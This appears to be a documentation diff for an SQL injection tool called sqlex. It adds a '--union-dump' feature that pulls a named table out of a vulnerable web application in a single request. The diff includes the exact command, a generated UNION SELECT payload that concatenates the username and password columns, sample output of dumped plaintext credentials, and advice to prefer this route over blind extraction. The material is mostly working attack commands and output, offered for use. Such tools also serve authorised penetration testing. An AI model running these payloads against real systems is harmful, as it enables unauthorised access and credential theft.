@@ -324,6 +324,58 @@ sqlex -u "http://target/filter?category=Gifts" -b --union-char --union-value 'yZ
 
 Costs one request per column on top of the count.
 
+### Reading a table through the UNION
+
+`--union-dump` is the step that returns data. Given a table and columns it reads every row
+out through the text column, in **one request**:
+
+```sh
+sqlex -u "http://target/filter?category=Pets" -b --union-dump -T users -C 'username,password'
+```
+
+```
+[INFO] union payload: ' UNION SELECT 'GuSILK'||COALESCE(CAST(username AS TEXT),'')||'HOroRU'||COALESCE(CAST(password AS TEXT),'')||'GuSILK',NULL FROM users--
+
+[INFO] dumping table 'users' (3 rows)
+
++---------------+----------------------+
+| username      | password             |
++---------------+----------------------+
+| administrator | jf5ilht1amqhdwu1xsi7 |
+| carlos        | 0yydft2kr04fooiauadp |
+| wiener        | ul33xy4wgvw4dldumj62 |
++---------------+----------------------+
+[INFO] 3 rows read through column 1 in a single request
+```
+
+It implies `--union-char`, which implies `--union-cols`, so one flag runs all three steps.
+Rows also land in the session CSV, the same as a blind `--dump`.
+
+**This is not inference.** Every other extraction path in sqlex costs roughly one request
+per bit; a UNION returns the whole table in one response. When a UNION is available, prefer
+it — the difference on a small credentials table is three orders of magnitude:
+
+| Path | Same 3 rows × 2 columns |
+| --- | --- |
+| `--union-dump` | 1 request |
+| blind `--dump` | several hundred requests |
+
+The named columns are concatenated into the usable text column, fenced between a random
+marker, and recovered from the body by that marker rather than by parsing the page — so it
+does not matter how the application renders the row. Per back end, the concatenation is
+`||` (PostgreSQL, Oracle), `CONCAT()` (MySQL) or `+` (SQL Server), and every column is cast
+to text and `COALESCE`d, because on most back ends one `NULL` field would otherwise
+annihilate the whole row rather than show as blank.
+
+Caveats:
+
+- `-T` and `-C` are required; `--union-dump` reads what you name, not the whole schema. Use
+  the blind `--tables`/`--columns` first if you do not know them.
+- If a value happens to contain the random separator the row cannot be split, and those
+  rows are counted and reported rather than mis-split.
+- A column that `--union-char` reports as `parsed` but not `visible` cannot carry a dump
+  either; the first `visible` column is used.
+
 ### When it refuses
 
 A ramp only counts if it actually found a boundary. If every `ORDER BY` ordinal up to the
@@ -354,9 +406,10 @@ sqlex -u "http://target/product?id=1" -b --union-cols --suffix '-- '
   `SELECT` is a syntax error there.
 - It needs no boolean oracle, so it still works on a target where detection only
   produced a time-based vector and inference would be too slow to be worth running.
-- The count is the *first* step of a UNION attack, not the whole attack: `sqlex` extracts
-  data by inference, not by UNION. What `--union-cols` and `--union-char` give you is a
-  payload with a working slot in it, ready to carry the attack on by hand.
+- `--union-cols`, `--union-char` and `--union-dump` are the three steps of a UNION attack:
+  how wide the query is, which slot takes a string, and what comes back through it. The
+  inferential techniques under `-t` are unrelated and still the only option when the query
+  results are not returned in the response.
 
 ### Speed up extraction
 
@@ -1034,6 +1087,7 @@ you have closed the terminal.
 | `--union-cols-max` | | Highest width both ramps will probe (default 30) |
 | `--union-char` | | Which columns carry string data (step 2; implies `--union-cols`) |
 | `--union-value` | | Pin the probe string instead of a random token |
+| `--union-dump` | | Read `-T`/`-C` out through the UNION in one request (step 3) |
 
 ### Evasion
 
